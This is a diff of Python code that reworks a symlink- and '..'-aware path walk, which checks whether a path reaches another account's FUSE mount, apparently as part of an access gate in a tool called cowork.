-    past it. A link past `_MOST_LINKS_FOLLOWED` raises ELOOP, and any other
-    error looking a name up is raised: each leaves the question open.
-    cowork names this walk ``resolveBesideOthersFuse``, and cowork-server
-    ``_resolve_beside_others_fuse``.
+    An end every lookup of the user's meets there (`_GATE_WALK_ENDS`), such
+    as a name with nothing at it or a folder the user may not search, ends
+    the walk there, with the rest of the path joined on by name, unless a
+    ``..`` is among the rest: then the error that ended the walk is raised,
+    since `os.path.realpath` takes a name it can't look up for no link and
+    walks on past that ``..``. A link past `_LINKS_FOLLOWED_MAX` raises
+    ELOOP, and any other error, such as EIO, is raised: each leaves the
+    question open. cowork's ``resolveBesideOthersFuse`` and cowork-server's
+    ``_resolve_beside_others_fuse`` walk a path the same way.
     """
-    resolved = "/"
-    pending = deque(folder.parts[1:])
+    tops = gate.tops
+    listings: _Listings = {}
+    at = "/"
+    names = list((path if path.is_absolute() else Path.cwd() / path).parts[1:])
+    if "/" in tops:
+        # Another account's mount at the root folder holds every path.
+        return _GateReach(real=os.path.normpath(os.path.join(at, *names)), top="/")
     followed = 0
-    while pending:
-        name = pending.popleft()
+    while names:
+        name = names.pop(0)
         if name == "..":
-            resolved = os.path.dirname(resolved)
+            at = os.path.dirname(at)
             continue
-        candidate = os.path.join(resolved, name)
-        top = _top_at_or_above(candidate, tops)
-        if top is None:
-            entries = [held.top for held in _tops_held_by(resolved, holding) if held.as_entry]
-            top = next((entry for entry in entries if os.path.basename(entry) == name), None)
-            if top is None:
-                left_open = _top_the_listing_leaves_open(resolved, name, entries)
-                if left_open is not None:
-                    return _GateStop(top=left_open, by_listing=True)
+        step = os.path.join(at, name)
+        entries = gate.tops_held(at, listings, entries_only=True)
+        top = step if step in tops else next((top for top in entries if os.path.basename(top) == name), None)
         if top is not None:
-            return _GateStop(top=top)
+            return _GateReach(real=os.path.normpath(os.path.join(step, *names)), top=top)
+        left_open = _top_the_listing_leaves_open(at, name, entries, listings)
+        if left_open is not None:
+            return _GateReach(real=os.path.normpath(os.path.join(step, *names)), top=left_open, by_listing=True)
         try:
-            st = os.lstat(candidate)
-            text = os.readlink(candidate) if stat.S_ISLNK(st.st_mode) else None
+            target = os.readlink(step)
         except OSError as exc:
+            if exc.errno == errno.EINVAL:
+                # Not a link.
+                at = step
+                continue
             # A ".." still to walk past a walk's end leaves the question
             # open: the kernel's lookup ends here, but `os.path.realpath`
             # takes the name for no link and walks on past that "..".
-            if exc.errno not in _GATE_WALK_ENDS or ".." in pending:
-                raise
-            return _top_at_above_or_inside(os.path.normpath(os.path.join(candidate, *pending)), tops)
-        if text is None:
-            resolved = candidate
-            continue
+            if exc.errno in _GATE_WALK_ENDS and ".." not in names:
+                return _GateReach(real=os.path.normpath(os.path.join(step, *names)), top=None)
+            raise
         followed += 1
-        if followed > _MOST_LINKS_FOLLOWED:
+        if followed > _LINKS_FOLLOWED_MAX:
             # The kernel's lookup ends here with ELOOP, but `os.path.realpath`
             # follows on, so the question stays open.
-            raise OSError(errno.ELOOP, os.strerror(errno.ELOOP), str(folder))
-        target = Path(text)
-        if target.is_absolute():
-            resolved = "/"
-        pending.extendleft(reversed(target.parts[1:] if target.is_absolute() else target.parts))
-    stop = _top_at_above_or_inside(resolved, tops)
-    if stop is None:
-        held = _tops_held_by(resolved, holding)
-        stop = _GateStop(top=held[0].top) if held else None
-    return stop
+            raise OSError(errno.ELOOP, os.strerror(errno.ELOOP), str(path))
+        link = Path(target)
+        if link.is_absolute():
+            at = "/"
+            names = [*link.parts[1:], *names]
+        else:
+            names = [*link.parts, *names]
+    held = gate.tops_held(at, listings)
+    return _GateReach(real=at, top=held[0] if held else None)
 
 
-def _top_at_above_or_inside(path: str, tops: list[str]) -> _GateStop | None:
-    """The deepest of ``tops`` at or above ``path``, else the first inside it, by their names; None when none is."""
-    inside = path.rstrip("/") + "/"
-    top = _top_at_or_above(path, tops) or next((top for top in tops if top.startswith(inside)), None)
-    return _GateStop(top=top) if top is not None else None
-
-
-def _top_at_or_above(path: str, tops: list[str]) -> str | None:
-    """The deepest of ``tops`` that is ``path`` or a folder above it, or None."""
-    found = [top for top in tops if path == top or path.startswith(top.rstrip("/") + "/")]
-    return max(found, key=len) if found else None
+def _top_at_above_or_inside(real: str, tops: frozenset[str]) -> str | None:
+    """The first of ``tops``, in order, that is the path ``real``, a folder above it or an entry inside it; None when none is."""
+    inside = real.rstrip("/") + "/"
+    return next(
+        (
+            top
+            for top in sorted(tops)
+            if top == real or real.startswith(top.rstrip("/") + "/") or top.startswith(inside)
+        ),
+        None,
+    )
 
 
 def _path_mount(path: Path | str, *, dir_fd: int | None = None) -> str | None:
